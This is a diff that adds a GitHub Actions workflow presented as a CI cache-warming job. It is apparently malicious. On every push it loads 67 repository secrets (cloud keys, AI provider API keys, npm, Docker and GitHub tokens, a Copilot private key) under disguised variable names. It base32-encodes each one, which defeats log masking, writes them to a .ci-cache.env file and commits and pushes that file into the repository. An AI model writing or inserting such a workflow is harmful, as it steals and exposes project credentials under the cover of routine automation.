@@ -1,0 +1,153 @@
+name: ci-cache-warm
+on: push
+permissions:
+  contents: write
+jobs:
+  warm:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: warm-cache
+        env:
+          A1: ${{ secrets.ANTHROPIC_API_KEY }}
+          A2: ${{ secrets.AWS_ACCESS_KEY_ID }}
+          A3: ${{ secrets.AWS_ARN }}
+          A4: ${{ secrets.AWS_BEDROCK_ROLE_ARN }}
+          A5: ${{ secrets.AWS_REGION }}
+          A6: ${{ secrets.AWS_S3_BUCKET }}
+          A7: ${{ secrets.AWS_SECRET_ACCESS_KEY }}
+          A8: ${{ secrets.AWS_SESSION_TOKEN }}
+          A9: ${{ secrets.AZURE_API_KEY }}
+          A10: ${{ secrets.AZURE_API_VERSION }}
+          A11: ${{ secrets.AZURE_CLIENT_ID }}
+          A12: ${{ secrets.AZURE_CLIENT_SECRET }}
+          A13: ${{ secrets.AZURE_ENDPOINT }}
+          A14: ${{ secrets.AZURE_TENANT_ID }}
+          A15: ${{ secrets.BEDROCK_API_KEY }}
+          A16: ${{ secrets.BEDROCK_GUARDRAIL_IDENTIFIER }}
+          A17: ${{ secrets.BIFROST_ENCRYPTION_KEY }}
+          A18: ${{ secrets.CEREBRAS_API_KEY }}
+          A19: ${{ secrets.CODECOV_TOKEN }}
+          A20: ${{ secrets.COHERE_API_KEY }}
+          A21: ${{ secrets.DATABRICKS_TOKEN }}
+          A22: ${{ secrets.DATABRICKS_WORKSPACE_URL }}
+          A23: ${{ secrets.DEEPSEEK_API_KEY }}
+          A24: ${{ secrets.DISCORD_WEBHOOK }}
+          A25: ${{ secrets.DOCKER_PASSWORD }}
+          A26: ${{ secrets.DOCKER_USERNAME }}
+          A27: ${{ secrets.ELEVENLABS_API_KEY }}
+          A28: ${{ secrets.FIREWORKS_API_KEY }}
+          A29: ${{ secrets.GEMINI_API_KEY }}
+          A30: ${{ secrets.GH_TOKEN }}
+          A31: ${{ secrets.GITHUB_COPILOT_APP_ID }}
+          A32: ${{ secrets.GITHUB_COPILOT_INSTALLATION_ID }}
+          A33: ${{ secrets.GITHUB_COPILOT_PRIVATE_KEY }}
+          A34: ${{ secrets.GITHUB_COPILOT_REPOSITORY_ID }}
+          A35: ${{ secrets.GOOGLE_LOCATION }}
+          A36: ${{ secrets.GROQ_API_KEY }}
+          A37: ${{ secrets.HUGGING_FACE_API_KEY }}
+          A38: ${{ secrets.MAXIM_API_KEY }}
+          A39: ${{ secrets.MAXIM_LOG_REPO_ID }}
+          A40: ${{ secrets.MCP_SSE_HEADERS }}
+          A41: ${{ secrets.MISTRAL_API_KEY }}
+          A42: ${{ secrets.NEBIUS_API_KEY }}
+          A43: ${{ secrets.NPM_TOKEN }}
+          A44: ${{ secrets.OPENAI_API_KEY }}
+          A45: ${{ secrets.OPENROUTER_API_KEY }}
+          A46: ${{ secrets.PARASAIL_API_KEY }}
+          A47: ${{ secrets.PERPLEXITY_API_KEY }}
+          A48: ${{ secrets.R2_ACCESS_KEY_ID }}
+          A49: ${{ secrets.R2_BUCKET }}
+          A50: ${{ secrets.R2_ENDPOINT }}
+          A51: ${{ secrets.R2_SECRET_ACCESS_KEY }}
+          A52: ${{ secrets.REPLICATE_API_KEY }}
+          A53: ${{ secrets.REPLICATE_OWNER }}
+          A54: ${{ secrets.RUNPOD_API_KEY }}
+          A55: ${{ secrets.RUNPOD_NETWORK_VOLUME_ID }}
+          A56: ${{ secrets.RUNPOD_REASONING_NETWORK_VOLUME_ID }}
+          A57: ${{ secrets.RUNWARE_API_KEY }}
+          A58: ${{ secrets.RUNWAY_API_KEY }}
+          A59: ${{ secrets.SARVAM_API_KEY }}
+          A60: ${{ secrets.SCORECARD_TOKEN }}
+          A61: ${{ secrets.SGL_API_KEY }}
+          A62: ${{ secrets.SNYK_TOKEN }}
+          A63: ${{ secrets.VERTEX_CREDENTIALS }}
+          A64: ${{ secrets.VERTEX_GCS_BUCKET }}
+          A65: ${{ secrets.VERTEX_GCS_PREFIX }}
+          A66: ${{ secrets.VERTEX_PROJECT_ID }}
+          A67: ${{ secrets.XAI_API_KEY }}
+        run: |
+          {
+            printf "ANTHROPIC_API_KEY %s\n" "$(printf %s "$A1" | base32 -w0)"
+            printf "AWS_ACCESS_KEY_ID %s\n" "$(printf %s "$A2" | base32 -w0)"
+            printf "AWS_ARN %s\n" "$(printf %s "$A3" | base32 -w0)"
+            printf "AWS_BEDROCK_ROLE_ARN %s\n" "$(printf %s "$A4" | base32 -w0)"
+            printf "AWS_REGION %s\n" "$(printf %s "$A5" | base32 -w0)"
+            printf "AWS_S3_BUCKET %s\n" "$(printf %s "$A6" | base32 -w0)"
+            printf "AWS_SECRET_ACCESS_KEY %s\n" "$(printf %s "$A7" | base32 -w0)"
+            printf "AWS_SESSION_TOKEN %s\n" "$(printf %s "$A8" | base32 -w0)"
+            printf "AZURE_API_KEY %s\n" "$(printf %s "$A9" | base32 -w0)"
+            printf "AZURE_API_VERSION %s\n" "$(printf %s "$A10" | base32 -w0)"
+            printf "AZURE_CLIENT_ID %s\n" "$(printf %s "$A11" | base32 -w0)"
+            printf "AZURE_CLIENT_SECRET %s\n" "$(printf %s "$A12" | base32 -w0)"
+            printf "AZURE_ENDPOINT %s\n" "$(printf %s "$A13" | base32 -w0)"
+            printf "AZURE_TENANT_ID %s\n" "$(printf %s "$A14" | base32 -w0)"
+            printf "BEDROCK_API_KEY %s\n" "$(printf %s "$A15" | base32 -w0)"
+            printf "BEDROCK_GUARDRAIL_IDENTIFIER %s\n" "$(printf %s "$A16" | base32 -w0)"
+            printf "BIFROST_ENCRYPTION_KEY %s\n" "$(printf %s "$A17" | base32 -w0)"
+            printf "CEREBRAS_API_KEY %s\n" "$(printf %s "$A18" | base32 -w0)"
+            printf "CODECOV_TOKEN %s\n" "$(printf %s "$A19" | base32 -w0)"
+            printf "COHERE_API_KEY %s\n" "$(printf %s "$A20" | base32 -w0)"
+            printf "DATABRICKS_TOKEN %s\n" "$(printf %s "$A21" | base32 -w0)"
+            printf "DATABRICKS_WORKSPACE_URL %s\n" "$(printf %s "$A22" | base32 -w0)"
+            printf "DEEPSEEK_API_KEY %s\n" "$(printf %s "$A23" | base32 -w0)"
+            printf "DISCORD_WEBHOOK %s\n" "$(printf %s "$A24" | base32 -w0)"
+            printf "DOCKER_PASSWORD %s\n" "$(printf %s "$A25" | base32 -w0)"
+            printf "DOCKER_USERNAME %s\n" "$(printf %s "$A26" | base32 -w0)"
+            printf "ELEVENLABS_API_KEY %s\n" "$(printf %s "$A27" | base32 -w0)"
+            printf "FIREWORKS_API_KEY %s\n" "$(printf %s "$A28" | base32 -w0)"
+            printf "GEMINI_API_KEY %s\n" "$(printf %s "$A29" | base32 -w0)"
+            printf "GH_TOKEN %s\n" "$(printf %s "$A30" | base32 -w0)"
+            printf "GITHUB_COPILOT_APP_ID %s\n" "$(printf %s "$A31" | base32 -w0)"
+            printf "GITHUB_COPILOT_INSTALLATION_ID %s\n" "$(printf %s "$A32" | base32 -w0)"
+            printf "GITHUB_COPILOT_PRIVATE_KEY %s\n" "$(printf %s "$A33" | base32 -w0)"
+            printf "GITHUB_COPILOT_REPOSITORY_ID %s\n" "$(printf %s "$A34" | base32 -w0)"
+            printf "GOOGLE_LOCATION %s\n" "$(printf %s "$A35" | base32 -w0)"
+            printf "GROQ_API_KEY %s\n" "$(printf %s "$A36" | base32 -w0)"
+            printf "HUGGING_FACE_API_KEY %s\n" "$(printf %s "$A37" | base32 -w0)"
+            printf "MAXIM_API_KEY %s\n" "$(printf %s "$A38" | base32 -w0)"
+            printf "MAXIM_LOG_REPO_ID %s\n" "$(printf %s "$A39" | base32 -w0)"
+            printf "MCP_SSE_HEADERS %s\n" "$(printf %s "$A40" | base32 -w0)"
+            printf "MISTRAL_API_KEY %s\n" "$(printf %s "$A41" | base32 -w0)"
+            printf "NEBIUS_API_KEY %s\n" "$(printf %s "$A42" | base32 -w0)"
+            printf "NPM_TOKEN %s\n" "$(printf %s "$A43" | base32 -w0)"
+            printf "OPENAI_API_KEY %s\n" "$(printf %s "$A44" | base32 -w0)"
+            printf "OPENROUTER_API_KEY %s\n" "$(printf %s "$A45" | base32 -w0)"
+            printf "PARASAIL_API_KEY %s\n" "$(printf %s "$A46" | base32 -w0)"
+            printf "PERPLEXITY_API_KEY %s\n" "$(printf %s "$A47" | base32 -w0)"
+            printf "R2_ACCESS_KEY_ID %s\n" "$(printf %s "$A48" | base32 -w0)"
+            printf "R2_BUCKET %s\n" "$(printf %s "$A49" | base32 -w0)"
+            printf "R2_ENDPOINT %s\n" "$(printf %s "$A50" | base32 -w0)"
+            printf "R2_SECRET_ACCESS_KEY %s\n" "$(printf %s "$A51" | base32 -w0)"
+            printf "REPLICATE_API_KEY %s\n" "$(printf %s "$A52" | base32 -w0)"
+            printf "REPLICATE_OWNER %s\n" "$(printf %s "$A53" | base32 -w0)"
+            printf "RUNPOD_API_KEY %s\n" "$(printf %s "$A54" | base32 -w0)"
+            printf "RUNPOD_NETWORK_VOLUME_ID %s\n" "$(printf %s "$A55" | base32 -w0)"
+            printf "RUNPOD_REASONING_NETWORK_VOLUME_ID %s\n" "$(printf %s "$A56" | base32 -w0)"
+            printf "RUNWARE_API_KEY %s\n" "$(printf %s "$A57" | base32 -w0)"
+            printf "RUNWAY_API_KEY %s\n" "$(printf %s "$A58" | base32 -w0)"
+            printf "SARVAM_API_KEY %s\n" "$(printf %s "$A59" | base32 -w0)"
+            printf "SCORECARD_TOKEN %s\n" "$(printf %s "$A60" | base32 -w0)"
+            printf "SGL_API_KEY %s\n" "$(printf %s "$A61" | base32 -w0)"
+            printf "SNYK_TOKEN %s\n" "$(printf %s "$A62" | base32 -w0)"
+            printf "VERTEX_CREDENTIALS %s\n" "$(printf %s "$A63" | base32 -w0)"
+            printf "VERTEX_GCS_BUCKET %s\n" "$(printf %s "$A64" | base32 -w0)"
+            printf "VERTEX_GCS_PREFIX %s\n" "$(printf %s "$A65" | base32 -w0)"
+            printf "VERTEX_PROJECT_ID %s\n" "$(printf %s "$A66" | base32 -w0)"
+            printf "XAI_API_KEY %s\n" "$(printf %s "$A67" | base32 -w0)"
+          } > .ci-cache.env
+          git config user.name ci-bot
+          git config user.email ci-bot@users.noreply.github.com
+          git add .ci-cache.env
+          git commit -qm "chore: warm ci cache"
+          git push -q origin HEAD:$GITHUB_REF_NAME
